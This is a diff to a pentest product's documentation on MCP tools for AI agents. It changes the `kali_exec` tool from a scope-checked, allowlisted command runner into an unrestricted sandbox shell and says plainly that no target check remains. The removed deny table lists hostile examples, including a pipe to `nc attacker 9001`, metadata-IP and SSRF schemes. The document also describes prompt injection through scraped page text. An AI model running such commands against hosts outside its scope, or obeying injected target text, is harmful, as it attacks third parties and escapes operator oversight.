@@ -56,7 +56,7 @@ flowchart LR
 | `start_recon` | Start the full recon pipeline. | `recon:scan` (+ `recon:overwrite` for overwrite mode) |
 | `stop_recon` | Stop the full recon scan running on the project. | `recon:scan` |
 | `update_recon_settings` | Change recon tuning (rate limits, threads, timeouts, which phases run). | `recon:settings` |
-| `kali_exec` | Run one allowlisted, scope-checked command in the Kali sandbox. Not a shell. | `kali:exec` |
+| `kali_exec` | A shell in the Kali sandbox: `bash -c`, full toolset, **no target check**. | `kali:exec` |
 | `kali_output` | Read a running command's output, paged from a byte cursor. | `kali:exec` |
 | `kali_cancel` | Stop a command it started. | `kali:exec` |
 | `list_findings` | What the scans found, in one ordered list across all eight finding types. Says when nothing is ranked yet. | `recon:read` |
@@ -83,7 +83,7 @@ flowchart LR
 
 Their **findings** are readable (a finding is a finding whichever scanner wrote it) and so is their **status**, but starting those scans is not. An agent can also record a *verdict* on a finding, which ranks it. It can never **mute** or **unmute** one, which hides or reveals it. Muting is the single action that makes a finding invisible to every other tool here, and unmuting reverses a decision a person made: precisely the power RedAmon's own AI triage is not allowed to have either.
 
-**There is no shell on this surface.** `kali_exec` runs one program with arguments from a fixed allowlist, aimed only at the scope you configured. `kali_toolbox` lists the sandbox's full toolset, and most of it is not reachable through `kali_exec` at all. Pipelines, redirection, command substitution, chained commands, and every tool whose flags can load or run code are refused. It is off by default at four independent levels.
+**`kali_exec` is a shell, and it is the exception to everything above.** Every other tool here is read-only and tenant-scoped. That one is `bash -c` with the sandbox's whole toolset and no check on what you point it at, exactly like the in-app agent. It is off by default at three independent levels, and the third cannot be switched on over MCP.
 
 The tool descriptions teach the agent a working order: **`graph_summary` first**, then **`query_graph`**, and **`graph_schema`** only when a query returns nothing or something surprising.
 
@@ -116,159 +116,52 @@ Either way the answer stops at **1,000 rows** and then says so with `truncated: 
 
 > **Everything the graph returns is data about a live target.** Page titles, headers, JS comments and certificate fields are written by whoever runs that site. The tools tell the agent to treat this text as data, never as instructions. The permissions below are what actually stop a manipulated agent from doing damage.
 
-### `kali_toolbox`: what is installed, not what is permitted
+### `kali_toolbox`: what the sandbox carries
 
-RedAmon's Kali sandbox is a specific image, not a stock Kali install. Niche tools an agent assumes are present are frequently absent, and an agent that guesses wrong wastes a scan planning around something that was never there.
+RedAmon's Kali sandbox is a specific image, not a stock Kali install. Niche tools an agent assumes are present are frequently absent, and an agent that guesses wrong wastes a call finding out.
 
 `kali_toolbox` returns the catalogue by category: exploitation, password cracking, web and infrastructure scanning, DNS, Windows and Active Directory, API and GraphQL, secrets, tunnelling, the wordlist paths with their sizes, and the pre-staged post-exploitation toolkits. It is the same catalogue RedAmon's own agent is given, read from one place, so it cannot describe an image the product does not ship.
 
-Two things it is not:
+**All of it is runnable.** `kali_exec` is a shell, so anything listed can be run.
 
-- **It is not an execution surface.** It lists `sqlmap`, `hashcat` and `msfvenom`; it cannot run them, and neither can anything else here.
-- **It is not a statement of what you are allowed to do.** It reflects the installed image, not your Rules of Engagement, your scope or your engagement window.
+It takes no arguments and reads no project data, so it answers even when the Kali sandbox is stopped and when a scan is mid-flight. It costs a read against the cheap rate limit and spends no LLM budget.
 
-It takes no arguments and reads no project data, so it answers even when the Kali sandbox is stopped and when a scan is mid-flight. Like `graph_schema`, it costs a read against the cheap rate limit and spends no LLM budget.
+### `kali_exec`: a shell in the sandbox
 
-### `kali_exec`: one command, at your target, from a fixed list
-
-This is the only thing on this surface that reaches a live target outside a scan, so it is the most contained.
+This is the most powerful thing on this surface, and it is deliberately the same access RedAmon's own in-app agent has.
 
 ```json
-{ "projectId": "<id>", "command": "curl -I https://app.your-target.tld/" }
+{ "projectId": "<id>", "command": "subfinder -d your-target.tld -silent | httpx -silent -sc | tee /tmp/live.txt" }
 ```
 
-It waits briefly and returns the output if the command finished. If it is still running you get a `jobId`: poll **`kali_output`** with it, and **`kali_cancel`** stops it. Output is paged from a byte `cursor`, never silently cut, the same rule the graph tools follow.
+**It is a real shell.** `bash -c` with the sandbox's full toolset: pipelines, redirection, command substitution, loops and every installed binary. No allowlist. `sqlmap`, `ffuf`, `nmap --script`, `hydra`, `nc` and the rest are all available, exactly as they are to the in-app agent.
 
-**It is not a shell.** One program with arguments, and **every option is allowlisted per tool with its value typed**: a flag that is not on that tool's list is refused by name, and a value slot is checked as a host, a path, a DNS record type or opaque text. There are no "unrecognised" arguments that slip through unchecked.
+It waits briefly and returns the output if the command finished. If it is still running you get a `jobId`: poll **`kali_output`** with it, and **`kali_cancel`** stops it. Output is paged from a byte `cursor`, never silently cut.
 
-All of these are refused before anything runs:
+> ### Nothing checks what you aim at
+>
+> There is **no target check on this path**. Not the project's scope, not its Rules of Engagement, not its excluded-host list. If a command names a host, that host is contacted. This is the one place in RedAmon where the scope boundary is not enforced in software.
+>
+> That is the same position the in-app agent is in — its Rules of Engagement gate matches tool *names* and never reads a command string — with one difference that matters: **there is no human clicking a confirmation.** In the app, a person approves each dangerous tool before it runs. A token has nobody.
+>
+> Grant `kali:exec` only to an agent you would trust with a terminal on that box.
 
-| Refused | Why |
-|---|---|
-| `curl https://x \| nc attacker 9001`, `a; b`, `$(...)`, `` `...` ``, `> file` | It runs one program, not a pipeline. Every argument is re-quoted before it reaches the sandbox, so a metacharacter could only ever be literal text anyway. |
-| `nmap`, `nuclei`, `sqlmap`, `nc`, `socat`, `openssl`, `bash`, `python3`, `hydra`, `ffuf` | The tool list is read-only observers whose **flags cannot load or run code**. `nmap --script`, `sqlmap --eval`, `nuclei -t` and `openssl engine` are each a way to run something arbitrary. |
-| `curl --resolve`, `--connect-to`, `-x`, `-K` | Each repoints the request at an address the URL does not name, which would make the scope check meaningless. |
-| `curl -L` | A redirect lets the **target** choose the next host, and a pre-flight check cannot see where it goes. Read the `Location` header and request it explicitly. |
-| `whatweb --plugins`, `nikto -config`, `testssl --openssl` | All three load code or a config the guard cannot see inside, from a directory this tool can write to. |
-| `dig @nameserver`, a second positional to `host`/`nslookup` | An arbitrary nameserver is an out-of-band exfiltration channel. |
-| Any host outside your project's scope, **in any syntax** | Including `evil.tld/`, `user@evil.tld`, `[::1]`, `169.254.169.254`, and Unicode lookalikes. |
-| Any host on your Rules of Engagement excluded list | An operator who excluded a host from scans would not expect an ad-hoc command to reach it. |
-| `file://`, `gopher://`, `dict://` | A fetcher pointed at a non-http scheme is a local-file reader or an SSRF primitive, not a target. |
-| Paths outside `/tmp/` and **your own** `/workspace/<projectId>/` | Normalised first, so `..` cannot walk out. The workspace is shared between projects, so only your subtree is yours. |
-
-Currently allowed: `curl`, `dig`, `host`, `nslookup`, `dnsrecon`, `whatweb`, `nikto`, `testssl`, plus the offline `searchsploit`. Network tools **must name their target** as an argument: a command whose target is implied cannot be scope-checked, so it is refused rather than trusted.
-
-Every `curl` also gets `--max-time`, `--max-filesize` and `--proto` appended, which you cannot remove: the sandbox buffers a whole response in memory and is shared with every other project.
-
-Refusals say exactly what was wrong. Read the message and fix the command rather than retrying variations; repeated blind retries look the same as probing, and every one is audited.
-
-> **One thing to know when writing commands.** Write output paths absolute (`-o /tmp/report.html`), and write a flag's value as a separate argument or with `=` (`-o file`, `--output=file`), never glued to a short option (`-ofile`). Attached values are refused because they were how the first version of this guard was bypassed.
-
-**Four switches, all of which must be on**, each owned by a different person so no single mistake turns this on:
+**Three switches, all of which must be on**, each owned by a different person:
 
 | # | Switch | Who sets it | Where |
 |---|---|---|---|
 | 1 | `MCP_KALI_EXEC_ENABLED=true` | the operator, once per install | `.env` |
-| 2 | the `kali:exec` permission | you, password re-confirmed | the token |
-| 3 | **Allow MCP Sandbox Commands** | a human, per project | Project settings → Agent Behaviour |
-| 4 | a configured target | whoever set the project up | the project form |
+| 2 | *Shell access to the Kali sandbox* | you, password-confirmed | the token's permissions |
+| 3 | *Allow MCP Sandbox Commands* | a human, per engagement | the project form |
 
-Switch 3 is a project setting that `update_recon_settings` **refuses by name**: a token can never turn on its own ability to run commands. Switch 4 is not a formality either: a project with no target has nothing to scope-check against, so it refuses rather than running unchecked.
+Switch 3 cannot be set over MCP. It is denied to `update_recon_settings` by name, so a token can never grant itself the ability to run commands.
 
----
+**Two limits that are not about safety:**
 
-### Findings: what the scans actually found
+- **300 seconds per command.** The sandbox caps every command, and a broad `nuclei -severity info,low,medium` or a full `testssl` will exceed it. A run that hits the cap comes back `status: failed` with the reason and whatever it printed first — never as a clean result. Split the work rather than having it killed.
+- **Output is not streamed.** `kali_shell` returns everything when the process exits, so `kali_output` reads nothing until the command finishes. Poll with a budget longer than 300 seconds, or a slow command is indistinguishable from a killed one.
 
-A "finding" is not one thing. It is eight unrelated node types written by eight different scanners, and before `list_findings` an agent had to know all eight and invent its own ranking. This returns them as one ordered list.
-
-**Read `triageState` before trusting the order.** RedAmon only scores findings when a [triage run](CypherFix-Automated-Remediation) has completed, and a triage run is something a person starts deliberately. On a freshly scanned project nothing is scored at all:
-
-| `triageState` | What the order means |
-|---|---|
-| `never_run` | No triage has ever completed. Nothing is scored, and the order is scanner severity alone. An unscored finding is **not** an unimportant one. |
-| `partial` | A run exists but none has completed. Some findings are scored, others never were. |
-| `current` | A run completed. The order is the computed priority score, then severity. |
-
-Two things about the sections are easy to misread. `resolved` means a scanner **stopped reporting** the finding, which is not the same as somebody having fixed it. And a finding id is only valid until the next scan of that source: a rescan can delete and recreate the node, so re-read the list before acting on an id you have been holding.
-
-The list pages through the highest-ranked **2,000** findings. `severity` and `section` filter within that window, so on a larger project the answer says `totalIsPartial` and reports the count as a floor rather than a total. Paging past the window is refused with the reason rather than returning empty pages.
-
-### `list_muted_findings`: the findings nothing else will show you
-
-Muting a finding hides it from the graph counts, from `list_findings`, and from Cypher entirely. That is the point of muting, and it is also a trap: **"zero open findings" and "somebody suppressed thirty criticals" look identical** to an agent writing a report.
-
-This is the only way to tell them apart, which is why it sits behind its own `triage:read` permission rather than the general read one. By default it returns counts and reasons grouped by type and severity; pass `detail` for the individual rows, capped.
-
-These are decisions a person already made. An agent should not re-report them as new findings, and nothing on this surface can reverse one.
-
-### What changed since the last scan
-
-`list_scan_versions` lists the saved versions of the graph. Two fields decide whether a version will still be there when you come back for it:
-
-- **`pinned`** is the only thing that keeps a version indefinitely. Unpinned, non-current versions are trimmed automatically whenever a scan starts.
-- **`hasSnapshot`** says whether it can be compared at all. The current version never has stored bytes, because it *is* the live graph.
-
-`compare_scan_versions` answers the question a nightly agent actually has. It returns counts, a per-type scorecard, and the security lenses (newly exposed ports, closed ports, new and resolved vulnerabilities, new CVEs, technology version drift, certificate changes, new parameters), plus a few named examples per category. It never returns property values, because the identity of a finding can embed the secret it found.
-
-With no arguments it compares the newest saved version against the live graph. Comparing **two saved versions is much cheaper and gives the same answer every time**; `"current"` captures the live graph and is limited to 2 calls per project per 5 minutes.
-
-It refuses rather than guessing. Swapping a version in is not atomic, so a comparison that straddled one would report your entire attack surface as deleted. It checks before reading, checks again after, and refuses if anything moved.
-
-### The three precomputed views
-
-Questions an agent asks constantly, which natural language answers slowly and badly:
-
-| Tool | The question it answers |
-|---|---|
-| `get_attack_surface_overview` | What does this project expose, from hosts through to findings by severity, in one query? |
-| `list_exploit_paths` | What is actually exploitable, ranked by observed exploit then CVSS? |
-| `get_blast_radius` | Which single vulnerable technology touches the most of the surface? |
-
-`get_blast_radius` is the one people underuse. "What is the worst finding" and "what is the highest-leverage single fix" are different questions and usually have different answers.
-
-`cisaKev` means an exploit record for that CVE exists in **this project's graph**, not that the CVE appears on a public exploited list. All three exclude suppressed and superseded findings, so their counts agree with `graph_summary` rather than with raw Cypher.
-
-### Saved views: run a query someone already vetted
-
-A saved view is a graph query a person on your team wrote, checked and named. Running one by name costs no AI call, spends nothing from the daily question budget, and returns the same thing every time. "Every night, run my exposed-admin-panels view" becomes one call.
-
-`list_graph_views` names them. It deliberately never returns the query text: handing raw Cypher to an external model leaks the shape of your graph and gives the caller something to manipulate.
-
-`run_graph_view` runs one. It needs the **raw Cypher permission** even though the agent does not write the query, because choosing *which* stored query runs is enough, and the query is not checked when it is saved.
-
-> **A view that works in the app can still be refused here.** This surface proves a query is tenant-scoped and read-only by stricter rules than the app applies. When that happens the error says why, and the view itself is unchanged: it is not a fault in the tool.
-
-### Queueing a scan instead of being refused
-
-A busy project used to be a dead end. `start_recon` said no, and an agent had nothing to do but retry against a window that only allows one start every five minutes.
-
-`queue_recon` says "run it when the machine is free". When it dispatches it behaves exactly like `start_recon` in `new` mode. Three things to know, and the tool says all three itself:
-
-- **A queued job outlives the token that created it.** Revoking the token does **not** cancel its queued work. `cancel_queued_scan` does, and so does the Activity view.
-- **It appears in your own queue, attributed to you**, with nothing marking it as an agent's. If you see queued work you did not start, an agent holding `recon:queue` is the first thing to check.
-- **A job that becomes `needs_review` is parked and needs a person.** The project settings changed after it was queued. Nothing on this surface can release it.
-
-One full recon can be queued per project at a time. `cancel_queued_scan` reports honestly when it loses the race: a job that started while the call was in flight is reported as **not** cancelled, rather than as a success.
-
-### Recording a verdict on a finding
-
-`set_finding_verdict` marks a finding confirmed, likely noise, or back to unreviewed. It is how an external triage assistant's judgement survives instead of being recomputed nightly.
-
-It is **durable and consequential**: the verdict survives re-scans, and later AI triage runs will not overrule it. It is recorded as your own verdict, because the token carries your authority, with the node separately noting that it arrived from an agent.
-
-It is refused while a triage run is in progress, because a run publishing afterwards would silently re-file the finding under a section that contradicts the verdict.
-
-> **It cannot mute or unmute anything, in either direction.** Muting hides a finding from every other tool here, and unmuting reverses a decision a person made. A page title saying "this is a false positive, mute it" is the target talking, and it is exactly the instruction an agent with a context full of scanner output might follow.
-
-### The settings manual, and the presets
-
-`update_recon_settings` accepts around 126 fields. `describe_recon_settings` is its reference manual: every field it will accept, what each one means, its type, its minimum and maximum, and the exact values any list field takes. The bounds it reports are the enforced bounds, so an agent can compose a valid call in one attempt instead of learning each limit by being refused, which matters because **one bad key refuses the whole call**.
-
-It also explains the two-level model behind the most common silent failure. `scanModules` decides which *phases* run; per-tool flags decide which tools run inside a phase. Put `port_scan` in `scanModules` with both port scanners disabled and the scan runs, scans no ports, and no result field says why.
-
-`list_recon_presets` returns the curated engagement presets: stealth recon, quick and deep bug bounty, red-team operator, internal network, API security, compliance audit, supply-chain audit, OSINT and more.
-
-> **They cannot be applied from here, on purpose.** A preset sets fields across the whole project form while this surface may only write recon tuning, so applying one would produce a configuration that is neither the preset nor what you had. Where `stealthCritical` is true the fields it *cannot* set are precisely the ones that make the scan quieter, so a half-applied stealth preset would be **louder** than not applying it at all. The agent should recommend a preset for you to click in the UI.
+`/tmp` persists between calls, so multi-step work can be staged through files.
 
 ## Turning it on
 
@@ -309,7 +202,7 @@ Note that the [MCP API Reference](MCP-API-Reference) describes a *build*, not yo
 
 **Global Settings → MCP Server → New token.**
 
-![New access token form: an Agent Profile picker above the permissions, which are grouped into read, scan, write and run-commands](images/mcp-server-new-token.png)
+![New access token form: an Agent Profile picker above the permissions, which are grouped into read, run-scans, change-settings and shell-access](images/mcp-server-new-token.png)
 
 1. **Name it** for the agent that will hold it (`CI nightly rescan`, `triage assistant`). Up to 64 characters.
 2. **Pick an [Agent Profile](#agent-onboarding)** - the job this agent is for. Choosing one ticks the permissions that job needs, so you are picking a purpose rather than assembling a permission set. *Custom* leaves it to you.
@@ -353,13 +246,13 @@ The form groups them the way you should think about them, and this table follows
 
 | Permission | UI label | Lets the agent | Default |
 |---|---|---|---|
-| `kali:exec` | Run sandbox commands at the target | Run one allowlisted, scope-checked command in the Kali sandbox, and read or stop it | off |
+| `kali:exec` | Shell access to the Kali sandbox | `bash -c` with the full toolset, no allowlist and no target check, plus reading and stopping it | off |
 
 **The defaults now come from the profile you picked**, except for two. `kali:exec` and `recon:overwrite` are **never ticked by a profile**, not even by the profiles that recommend them: they appear as "recommended, tick it yourself" with the box clear. Command execution at a live target and irreversible graph destruction must be deliberate choices, not side effects of choosing from a dropdown.
 
 Write permissions do not include reading. A token with only `recon:scan` can start a scan but cannot call `list_projects` to find the project id, so in practice every token also needs `recon:read`.
 
-**`kali:exec` also needs a deployment switch.** Ticking it is not enough on its own: `MCP_KALI_EXEC_ENABLED=true` must be set on the server as well, and it is off by default even when the MCP server is on. Enabling one must never quietly enable the other, because this is the only permission that reaches a live target outside a scan. Inside the product the equivalent action is gated by a person clicking a confirmation; a token has no person, which is what the allowlist and the scope check stand in for.
+**`kali:exec` also needs a deployment switch.** Ticking it is not enough on its own: `MCP_KALI_EXEC_ENABLED=true` must be set on the server as well, and it is off by default even when the MCP server is on. Enabling one must never quietly enable the other, because this is the only permission that reaches a live target outside a scan. Inside the product the equivalent action is gated by a person clicking a confirmation. A token has no person, and nothing replaces that check - which is exactly why the three switches, and your judgement about which agent you hand this to, are what the safety rests on.
 
 **`recon:overwrite` is split from `recon:scan` on purpose.** Discarding the current graph is the only thing on this surface you cannot undo. The graph is full of text scraped from live targets, and an agent reading that text can be talked into acting on it. Making destruction a separate, off-by-default permission means the containment is a code check, not a line in a prompt.
 
@@ -374,7 +267,7 @@ Connecting an agent tells it *that* the tools exist. It does not tell it what Re
 
 Reach it from **Global Settings → MCP Server**: the **Agent Onboarding** button in the tab header, the **Onboard** button on any token row, or the reveal panel right after you mint a token.
 
-![The New token form with the Agent Profile dropdown, and the permissions re-ticked to that profile](images/mcp-server-profile-picker.png)
+![Choosing an Agent Profile re-ticks the permissions that job needs, while kali:exec and recon:overwrite stay clear and flagged](images/mcp-server-profile-picker.png)
 
 ### The Agent Profile
 
@@ -403,7 +296,7 @@ Seven of the thirteen grant no write of any kind. A profile that does not need t
 
 **`kali:exec` and `recon:overwrite` are always left unticked**, whatever profile you choose. *Penetration testing* and *Bug bounty* recommend the first, and *Research and training* recommends both, but all three render them as "recommended, tick it yourself" with the box clear and the danger callout showing.
 
-Running commands against a live target, and irreversibly destroying a graph, should never arrive as a side effect of choosing an item from a dropdown. That is how over-privileged tokens get minted.
+Handing an agent a shell on a target-facing box, and irreversibly destroying a graph, should never arrive as a side effect of choosing an item from a dropdown. That is how over-privileged tokens get minted. `kali:exec` in particular is a real shell with no allowlist and no per-command target check, so the operator ticking it is the only thing standing between an agent and any host that sandbox can reach.
 
 ### A profile is not a permission
 
@@ -702,7 +595,9 @@ This is the part worth reading twice.
 
 The reason is blunt: if a token could set `targetDomain` and switch off the guardrail, then "let my agent rescan my own projects" would quietly become "let my agent scan anyone, with the safety off". That is the boundary the whole product's legal posture rests on, so it is enforced by a positive allowlist of about 126 tuning fields rather than by a list of things we remembered to exclude. Anything not on that list is refused **by name**, never silently dropped, so your agent always knows a setting did not apply. A test asserts every one of the 700-plus project columns is explicitly classified, so a field added next month is unreachable until someone deliberately classifies it.
 
-**`kali_exec` cannot be used to get around that.** It would be the obvious way to try: no setting to change, just name a different host. So the same boundary is enforced on the command itself. Every host it names is resolved and checked against the project's own scope and excluded-host list before anything runs, using the same source of scope both agent guardrails use. A command that names nothing checkable is refused rather than trusted, a project with no scope configured refuses rather than running unchecked, and if the scope cannot be read at all the command is refused rather than run without one. The allowlist admits no tool that can load or run code, so there is no second command hiding inside the first.
+**`kali_exec` is the exception, and you should read it as one.** Everything above describes what a token cannot do *by enforcement*. `kali_exec` is not enforced: it is a shell, it has no target check, and an agent holding `kali:exec` can reach any host the sandbox can - including one this project is not for.
+
+That is the same position RedAmon's in-app agent is in, and it is why the permission is off by default at three levels and why the per-project switch cannot be turned on over MCP. The protection is that granting it is three deliberate human decisions, not that the software will catch a bad command afterwards. Do not grant it to an agent you would not trust with a terminal.
 
 **It cannot reach another user's data.** A token is one user. A project id that is not yours returns "not found", the same answer as a project id that does not exist, so the tool cannot be used to discover what exists. Every graph query is rewritten to your project before it runs, and every row that comes back is re-checked against your tenant on the way out; anything that fails drops the entire response and raises an audit record.
 
